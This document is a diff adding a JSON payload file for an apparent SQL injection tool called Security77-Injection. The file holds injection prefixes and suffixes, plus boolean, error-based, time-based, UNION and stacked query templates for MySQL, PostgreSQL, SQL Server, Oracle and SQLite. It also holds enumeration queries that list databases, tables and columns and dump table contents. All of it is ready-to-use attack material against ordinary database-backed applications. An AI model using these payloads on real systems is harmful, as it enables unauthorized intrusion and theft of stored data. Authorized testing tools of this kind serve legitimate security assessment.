@@ -1,0 +1,164 @@
+{
+  "_comment": "Injection boundaries + payloads for Security77-Injection. Tokens: [P]=prefix [S]=suffix [RND]/[RND2]=random ints [STR]=marker string [SLEEP]=delay secs [DELIM]=delimiter [COLS]=NULL,NULL,... [Q]=inner query. 'level' gates how many boundaries are used (1=fast .. 5=exhaustive). Edit freely.",
+
+  "boundaries": [
+    {"prefix": "",      "suffix": "",          "level": 1, "clause": "num",    "ptype": "numeric"},
+    {"prefix": "",      "suffix": "-- -",      "level": 1, "clause": "num",    "ptype": "numeric"},
+    {"prefix": "",      "suffix": "#",         "level": 2, "clause": "num",    "ptype": "numeric"},
+    {"prefix": "'",     "suffix": "-- -",      "level": 1, "clause": "string", "ptype": "single"},
+    {"prefix": "'",     "suffix": "",          "level": 2, "clause": "string", "ptype": "single"},
+    {"prefix": "'",     "suffix": "#",         "level": 2, "clause": "string", "ptype": "single"},
+    {"prefix": "'",     "suffix": "'",         "level": 3, "clause": "string", "ptype": "single"},
+    {"prefix": "\"",    "suffix": "-- -",      "level": 2, "clause": "string", "ptype": "double"},
+    {"prefix": "\"",    "suffix": "",          "level": 3, "clause": "string", "ptype": "double"},
+    {"prefix": "')",    "suffix": "-- -",      "level": 3, "clause": "paren",  "ptype": "single"},
+    {"prefix": "')",    "suffix": "#",         "level": 4, "clause": "paren",  "ptype": "single"},
+    {"prefix": "'))",   "suffix": "-- -",      "level": 4, "clause": "paren",  "ptype": "single"},
+    {"prefix": "')))",  "suffix": "-- -",      "level": 5, "clause": "paren",  "ptype": "single"},
+    {"prefix": ")",     "suffix": "-- -",      "level": 4, "clause": "paren",  "ptype": "numeric"},
+    {"prefix": "))",    "suffix": "-- -",      "level": 5, "clause": "paren",  "ptype": "numeric"},
+    {"prefix": "\")",   "suffix": "-- -",      "level": 4, "clause": "paren",  "ptype": "double"},
+    {"prefix": "`",     "suffix": "-- -",      "level": 5, "clause": "backtick","ptype": "backtick"},
+    {"prefix": "'||",   "suffix": "-- -",      "level": 5, "clause": "string", "ptype": "oracle"}
+  ],
+
+  "heuristic_probes": ["'", "\"", "')", "';", "\\", "'\"", ")", "`", "'--", " AND 1=1-- -"],
+
+  "boolean": [
+    {"true": "[P] AND [RND]=[RND][S]",            "false": "[P] AND [RND]=[RND2][S]"},
+    {"true": "[P] OR [RND]=[RND][S]",             "false": "[P] AND [RND]=[RND2][S]"},
+    {"true": "[P] AND [RND] LIKE [RND][S]",       "false": "[P] AND [RND] LIKE [RND2][S]"},
+    {"true": "[P] AND ([RND]=[RND])[S]",          "false": "[P] AND ([RND]=[RND2])[S]"}
+  ],
+
+  "error": {
+    "MySQL": [
+      "[P] AND extractvalue(1,concat(0x7e,([Q]),0x7e))[S]",
+      "[P] AND updatexml(1,concat(0x7e,([Q]),0x7e),1)[S]",
+      "[P] AND (SELECT 1 FROM (SELECT count(*),concat((SELECT ([Q])),0x7e,floor(rand(0)*2))x FROM information_schema.plugins GROUP BY x)a)[S]",
+      "[P] AND GTID_SUBSET(concat(0x7e,([Q]),0x7e),[RND])[S]",
+      "[P] OR extractvalue(1,concat(0x7e,([Q]),0x7e))[S]",
+      "[P] PROCEDURE ANALYSE(extractvalue(1,concat(0x7e,([Q]))),1)[S]"
+    ],
+    "PostgreSQL": [
+      "[P] AND [RND]=cast(([Q]) as numeric)[S]",
+      "[P] AND [RND]=cast(([Q])::text as numeric)[S]",
+      "[P] AND [RND]=(SELECT [Q])::int[S]"
+    ],
+    "Microsoft SQL Server": [
+      "[P] AND [RND]=convert(int,([Q]))[S]",
+      "[P] AND [RND]=cast(([Q]) as int)[S]",
+      "[P];SELECT [RND] WHERE [RND]=convert(int,([Q]))[S]"
+    ],
+    "Oracle": [
+      "[P] AND [RND]=ctxsys.drithsx.sn(1,([Q]))[S]",
+      "[P] AND [RND]=utl_inaddr.get_host_name(([Q]))[S]",
+      "[P] AND [RND]=dbms_utility.sqlid_to_sqlhash(([Q]))[S]"
+    ],
+    "SQLite": [
+      "[P] AND [RND]=likelihood([RND],([Q]))[S]",
+      "[P] AND [RND]=(SELECT ([Q]))[S]"
+    ]
+  },
+
+  "time": {
+    "MySQL": [
+      "[P] AND SLEEP([SLEEP])[S]",
+      "[P] OR SLEEP([SLEEP])[S]",
+      "[P] AND (SELECT [RND] FROM (SELECT SLEEP([SLEEP]))x)[S]",
+      "[P] AND [RND]=IF([RND]=[RND],SLEEP([SLEEP]),0)[S]",
+      "[P] AND [RND]=BENCHMARK(5000000,MD5([RND]))[S]"
+    ],
+    "PostgreSQL": [
+      "[P] AND [RND]=(SELECT [RND] FROM PG_SLEEP([SLEEP]))[S]",
+      "[P];SELECT PG_SLEEP([SLEEP])[S]",
+      "[P] OR [RND]=(SELECT [RND] FROM PG_SLEEP([SLEEP]))[S]"
+    ],
+    "Microsoft SQL Server": [
+      "[P] WAITFOR DELAY '0:0:[SLEEP]'[S]",
+      "[P];WAITFOR DELAY '0:0:[SLEEP]'[S]",
+      "[P] IF([RND]=[RND]) WAITFOR DELAY '0:0:[SLEEP]'[S]"
+    ],
+    "Oracle": [
+      "[P] AND [RND]=DBMS_PIPE.RECEIVE_MESSAGE('[STR]',[SLEEP])[S]",
+      "[P] AND [RND]=(SELECT COUNT(*) FROM ALL_USERS T1,ALL_USERS T2,ALL_USERS T3,ALL_USERS T4,ALL_USERS T5)[S]"
+    ],
+    "SQLite": [
+      "[P] AND [RND]=(SELECT COUNT(*) FROM sqlite_master,sqlite_master,sqlite_master,sqlite_master)[S]",
+      "[P] AND [RND]=RANDOMBLOB([SLEEP]00000000)[S]"
+    ]
+  },
+
+  "union": {
+    "comment": "UNION column discovery. [COLS] is replaced with NULL,NULL,... or the position-marked variant.",
+    "orderby": "[P] ORDER BY [N][S]",
+    "union_null": "[P] UNION ALL SELECT [COLS][S]",
+    "union_marked": "[P] UNION ALL SELECT [MARKEDCOLS][S]",
+    "max_columns": 25
+  },
+
+  "stacked": {
+    "MySQL": ["[P];SELECT SLEEP([SLEEP])-- -"],
+    "PostgreSQL": ["[P];SELECT PG_SLEEP([SLEEP])-- -"],
+    "Microsoft SQL Server": ["[P];WAITFOR DELAY '0:0:[SLEEP]'-- -"]
+  },
+
+  "enum_queries": {
+    "comment": "Generic sub-queries used as [Q] for error/union/blind readout. DBMS-specific.",
+    "MySQL": {
+      "banner": "version()",
+      "current_user": "current_user()",
+      "current_db": "database()",
+      "hostname": "@@hostname",
+      "dbs": "(SELECT group_concat(schema_name SEPARATOR 0x7c) FROM information_schema.schemata)",
+      "tables": "(SELECT group_concat(table_name SEPARATOR 0x7c) FROM information_schema.tables WHERE table_schema=0x[DB])",
+      "columns": "(SELECT group_concat(column_name SEPARATOR 0x7c) FROM information_schema.columns WHERE table_schema=0x[DB] AND table_name=0x[TBL])",
+      "dump": "(SELECT group_concat([COL] SEPARATOR 0x7c) FROM [DB].[TBL])",
+      "count": "(SELECT count(*) FROM [DB].[TBL])"
+    },
+    "PostgreSQL": {
+      "banner": "version()",
+      "current_user": "current_user",
+      "current_db": "current_database()",
+      "hostname": "inet_server_addr()",
+      "dbs": "(SELECT string_agg(datname,'|') FROM pg_database)",
+      "tables": "(SELECT string_agg(table_name,'|') FROM information_schema.tables WHERE table_schema='public')",
+      "columns": "(SELECT string_agg(column_name,'|') FROM information_schema.columns WHERE table_name='[TBL]')",
+      "dump": "(SELECT string_agg([COL]::text,'|') FROM [TBL])",
+      "count": "(SELECT count(*) FROM [TBL])"
+    },
+    "Microsoft SQL Server": {
+      "banner": "@@version",
+      "current_user": "system_user",
+      "current_db": "db_name()",
+      "hostname": "host_name()",
+      "dbs": "(SELECT STRING_AGG(name,'|') FROM master..sysdatabases)",
+      "tables": "(SELECT STRING_AGG(name,'|') FROM [DB]..sysobjects WHERE xtype='U')",
+      "columns": "(SELECT STRING_AGG(name,'|') FROM syscolumns WHERE id=object_id('[TBL]'))",
+      "dump": "(SELECT STRING_AGG(cast([COL] as nvarchar(4000)),'|') FROM [TBL])",
+      "count": "(SELECT count(*) FROM [TBL])"
+    },
+    "Oracle": {
+      "banner": "(SELECT banner FROM v$version WHERE rownum=1)",
+      "current_user": "user",
+      "current_db": "(SELECT global_name FROM global_name)",
+      "hostname": "(SELECT host_name FROM v$instance)",
+      "dbs": "(SELECT listagg(username,'|') WITHIN GROUP (ORDER BY username) FROM all_users)",
+      "tables": "(SELECT listagg(table_name,'|') WITHIN GROUP (ORDER BY table_name) FROM all_tables)",
+      "columns": "(SELECT listagg(column_name,'|') WITHIN GROUP (ORDER BY column_name) FROM all_tab_columns WHERE table_name='[TBL]')",
+      "dump": "(SELECT listagg([COL],'|') WITHIN GROUP (ORDER BY [COL]) FROM [TBL])",
+      "count": "(SELECT count(*) FROM [TBL])"
+    },
+    "SQLite": {
+      "banner": "sqlite_version()",
+      "current_user": "'sqlite'",
+      "current_db": "'main'",
+      "hostname": "'localhost'",
+      "dbs": "'main'",
+      "tables": "(SELECT group_concat(name,'|') FROM sqlite_master WHERE type='table')",
+      "columns": "(SELECT group_concat(name,'|') FROM pragma_table_info('[TBL]'))",
+      "dump": "(SELECT group_concat([COL],'|') FROM [TBL])",
+      "count": "(SELECT count(*) FROM [TBL])"
+    }
+  }
+}
